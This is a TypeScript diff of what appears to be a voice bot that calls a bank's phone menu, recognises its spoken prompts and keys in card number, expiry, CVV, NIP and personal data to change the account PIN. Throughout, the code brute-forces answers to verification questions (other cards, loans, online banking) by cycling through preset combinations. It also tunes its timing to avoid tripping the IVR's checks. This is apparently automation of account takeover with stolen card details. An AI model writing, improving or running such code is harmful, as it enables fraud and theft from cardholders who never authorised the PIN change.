-      const nextCombo = base + 1;
+    if (state.lastKey && ULTIMAS.has(state.lastKey)) {
+      const baseIndex = state.comboIndex ?? 0;
+      const nextCombo = baseIndex + 1;
       if ((state.ronda ?? 1) >= 2 || nextCombo >= CLAVE_COMBINATIONS.length) {
         state.failReason = "combos_exhausted";
-        state.failPhrase = speechResult.slice(0, 200).trim();
         return finish(false);
       }
       state.ronda = 2;
       state.attempts = {};
-      state.combo2 = CLAVE_COMBINATIONS[nextCombo] as unknown as Partial<Record<string, string>>;
+      state.combo2 = CLAVE_COMBINATIONS[nextCombo];
       state.comboIndex = nextCombo;
       return keepListening();
     }
     return keepListening();
   }
 
+  // El IVR pide la nueva clave: seleccionar 2 (cambio de clave) y capturarla.
   if (isSuccessPhrase(speechResult)) {
     response.play({ digits: `2wwww${newClave}` });
     state.phase = "confirm";
     return keepListening();
   }
 
-  const sr = (speechResult ?? "").toLowerCase();
-  if (/obtener.*clave|cambiar.*clave/.test(sr) && /marca\s*(1|uno)\b/.test(sr)) {
-    if ((state.attempts["card"] ?? 0) >= 2) {
+  // Menú explícito "para obtener o cambiar tu clave marca 1": no es una pregunta de datos.
+  if (/obtener|cambiar/i.test(speechResult) && /clave/i.test(speechResult) && /marca\s*(?:1|uno)/i.test(speechResult)) {
+    if ((state.attempts.card ?? 0) >= 2) {
       state.failReason = "question_attempts_exhausted";
       return finish(false);
     }
-    response.play({ digits: "wwwwwwww1" });
+    response.play({ digits: `${"w".repeat(8)}1` });
     return keepListening();
   }
 
@@ -503,65 +535,76 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
   if (key === null) return keepListening();
 
   if (key === "token") {
-    if (!/capturar|generar|celular|dispositivo/.test(sr)) return keepListening();
-    if ((state.attempts["token"] ?? 0) >= 1) return keepListening();
+    if (!/capturar|generar|celular|dispositivo/i.test(speechResult)) return keepListening();
+    if ((state.attempts.token ?? 0) >= 1) return keepListening();
     playDigits(response, "2", "token");
     state.tokenDancing = true;
     state.tokenDancingCount = 0;
-    state.attempts["token"] = 1;
+    state.attempts.token = 1;
     return keepListening();
   }
 
   if (key === "card" || key === "vencimiento" || key === "cvv") {
-    const n = state.attempts[key] ?? 0;
-    if (n >= MAX_ANSWER_TRIES) {
+    const attempt = state.attempts[key] ?? 0;
+    if (attempt >= MAX_ANSWER_TRIES) {
       state.failReason = key === "card" ? "card_invalid" : "question_attempts_exhausted";
       return finish(false);
     }
-    const digits =
-      key === "card" ? inputs.card : key === "vencimiento" ? inputs.expiry : inputs.cvv;
+    const digits = key === "card" ? inputs.card : key === "vencimiento" ? inputs.expiry : inputs.cvv;
     if (key === "card") {
-      response.play({ digits: `${n > 0 ? "wwww" : "wwwwww"}${digits}` });
+      // El menú raíz tarda ~5 s en enumerar las opciones antes de armar el colector;
+      // en reintentos la frase es corta y basta una espera menor.
+      response.play({ digits: `${attempt > 0 ? "wwww" : "wwwwww"}${inputs.card}` });
     } else {
-      playDigits(response, digits, key, n);
+      playDigits(response, digits, key, attempt);
     }
-    state.attempts[key] = n + 1;
+    state.attempts[key] = attempt + 1;
     state.lastKey = key;
     return keepListening();
   }
 
   if (PERSONAL_KEYS.has(key)) {
-    const attempted = state.attempts[key] ?? 0;
-    if (attempted >= MAX_ANSWER_TRIES) {
+    const attempt = state.attempts[key] ?? 0;
+    if (attempt >= MAX_ANSWER_TRIES) {
       state.failReason = "question_attempts_exhausted";
       return finish(false);
     }
-    playDigits(response, personalValue(key, inputs), key, attempted);
-    state.attempts[key] = attempted + 1;
+    playDigits(response, personalValue(key, inputs), key, attempt);
+    state.attempts[key] = attempt + 1;
     state.lastKey = key;
     return keepListening();
   }
 
   const attempt = state.attempts[key] ?? 0;
-  const tailCue =
-    key === "fechaNac" ? /\ba[nñ]o\b/i
-    : key === "cp" ? /postal/i
-    : key === "telefono" ? /tel[eé]fono/i
-    : key === "nip" ? /\bnip\b/i
-    : undefined;
-  if (tailCue && attempt === 0 && speechResult.length < 70 && !tailCue.test(sr)) {
-    return keepListening();
-  }
 
+  // Fragmento corto sin la cola de la pregunta (p. ej. "…la captura de tu código postal" antes
+  // de "a 5 dígitos", o el NIP antes de "a 4 dígitos"): el ASR cortó la frase y el colector del
+  // IVR aún no arma. Esperar la continuación en vez de marcar en falso. Solo en el primer intento.
+  const tailCue = /d[ií]gitos|tel[eé]fono\s+celular|diez\s+d[ií]gitos/i.test(speechResult);
   if (
-    key === "otrasTarjetas" && attempt > 0 && speechResult.length < 50 &&
-    /marca\s+(uno|dos|\d)\b/i.test(speechResult) &&
-    !/\bsi\s+(no\s+)?tienes\b/i.test(speechResult)
+    (key === "fechaNac" || key === "cp" || key === "telefono" || key === "nip") &&
+    attempt === 0 &&
+    speechResult.length < 70 &&
+    !tailCue
   ) {
     return keepListening();
   }
 
-  if (key === "banca" && attempt > 0 && !OPTION_CUE.test(sr)) {
+  // Otras tarjetas: el ASR corta la cola ("si no tienes…") y, si se marca 1 antes de oírla,
+  // el IVR da por hecho que SÍ hay otra tarjeta y pasa a pedir datos de esa tarjeta.
+  if (
+    key === "otrasTarjetas" &&
+    attempt > 0 &&
+    speechResult.length < 60 &&
+    /si\s+tienes|si\s+cuentas|marca\s*(?:1|uno)/i.test(speechResult) &&
+    !/si\s+no\s+tienes/i.test(speechResult)
+  ) {
+    return keepListening();
+  }
+
+  // Banca en línea: el ASR entrega "registras usuario y contraseña" sin las opciones; responder
+  // antes de oír "marca 1/2" hace que el IVR interprete que SÍ hay usuario y pida esa contraseña.
+  if (key === "banca" && attempt > 0 && !OPTION_CUE.test(speechResult)) {
     return keepListening();
   }
 
@@ -571,24 +614,29 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
   }
 
   const combo = comboActual(state);
-  const hasCompra = /compra|consumo/.test(sr);
-  const hasAuto = /automotriz/.test(sr);
+  const pair = OPTION_ANSWERS[key];
+
+  // Compra + automotriz llegan JUNTAS en una sola frase. Hay que contestar las dos:
+  // primero compra (según combo), después automotriz (2). Si solo se contesta compra,
+  // el 1/2 de automotriz se queda en el buffer del IVR y la siguiente pregunta
+  // (hipotecario) lo lee como respuesta suya → "información incorrecta" y reinicio.
+  const hasCompra = /compra|consumo/i.test(speechResult);
+  const hasAuto = /automotriz|autom[oó]vil|cr[eé]dito\s+de\s+auto/i.test(speechResult);
   if (hasCompra && hasAuto) {
-    const compraVal = combo?.["compra"] ?? OPTION_ANSWERS.compra[0];
-    const autoVal = combo?.["automotriz"] ?? OPTION_ANSWERS.automotriz[0];
+    const compraVal = combo?.compra ?? "2";
+    const autoVal = OPTION_ANSWERS.automotriz?.[0] ?? "2";
     response.play({ digits: `ww${compraVal}ww${autoVal}` });
-    state.attempts["compra"] = (state.attempts["compra"] ?? 0) + 1;
-    state.attempts["automotriz"] = (state.attempts["automotriz"] ?? 0) + 1;
+    state.attempts.compra = (state.attempts.compra ?? 0) + 1;
+    state.attempts.automotriz = (state.attempts.automotriz ?? 0) + 1;
     state.lastKey = "automotriz";
     return keepListening();
   }
 
-  const pair = OPTION_ANSWERS[key as keyof typeof OPTION_ANSWERS];
-  const value =
-    key === "banca"
-      ? bancaValue(includeToken, attempt)
-      : (combo?.[key] ?? (pair?.[0] ?? "2"));
-  playOptionDigits(response, value, key, speechResult);
+  const value = key === "banca"
+    ? bancaValue(includeToken, attempt)
+    : combo?.[key] ?? pair?.[0] ?? "2";
+
+  playOptionDigits(response, value, key, attempt, speechResult);
   state.attempts[key] = attempt + 1;
   state.lastKey = key;
   return keepListening();
